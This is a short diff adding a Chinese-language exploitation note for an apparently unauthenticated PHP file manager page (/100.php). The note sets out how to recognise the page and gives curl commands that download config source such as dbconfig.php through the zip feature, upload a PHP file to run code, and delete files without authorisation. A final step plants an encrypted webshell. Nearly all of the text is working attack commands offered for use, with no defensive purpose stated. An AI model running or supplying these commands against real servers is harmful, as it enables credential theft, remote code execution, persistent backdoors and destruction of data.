@@ -1,0 +1,18 @@
+# 判定指纹
+GET /100.php → 200 宝塔风格文件管理器页面（📦压缩选中项目/📤上传文件/新建文件夹/当前路径输入框），无需登录。
+关键代码（zip-read 取自 100.php 自身源码）：
+- 上传: if(isset($_FILES['upload_file'])){ $target=$dir.'/'.basename($_FILES['upload_file']['name']); move_uploaded_file(...,$target); }
+- zip: POST zip_selected=1&selected[]=文件 → ZipArchive 打包后 readfile 回传并 unlink
+- 删除: ?dir=<目录>&delete=<名> → basename 后 unlink/rmdir，无鉴权
+- $dir=realpath($_GET['dir']) 任意已存在目录；open_basedir 限制读取范围（webroot 外目录返回「目录不存在」）
+
+# 利用命令
+# 1) 任意读 PHP 源码（含会被执行的 .php）：
+curl -sk -X POST "https://T/100.php?dir=/www/wwwroot/T/config" -d "zip_selected=1" -d "selected[]=dbconfig.php" -o out.zip && unzip -p out.zip dbconfig.php
+# 2) 上传 getshell：
+printf '<?php echo "PWN-OK ".PHP_VERSION;' > p.php
+curl -sk -X POST "https://T/100.php?dir=/www/wwwroot/T" -F "upload_file=@p.php"
+curl -sk "https://T/p.php"   # 200 回显=执行
+# 3) 未授权任意删除（破坏性，谨慎）：
+curl -sk "https://T/100.php?dir=/www/wwwroot/T&delete=FILE"
+# 4) 上传 ARTEX phpenc 加密马后 register_session(lang=phpenc, secret=key_b64)
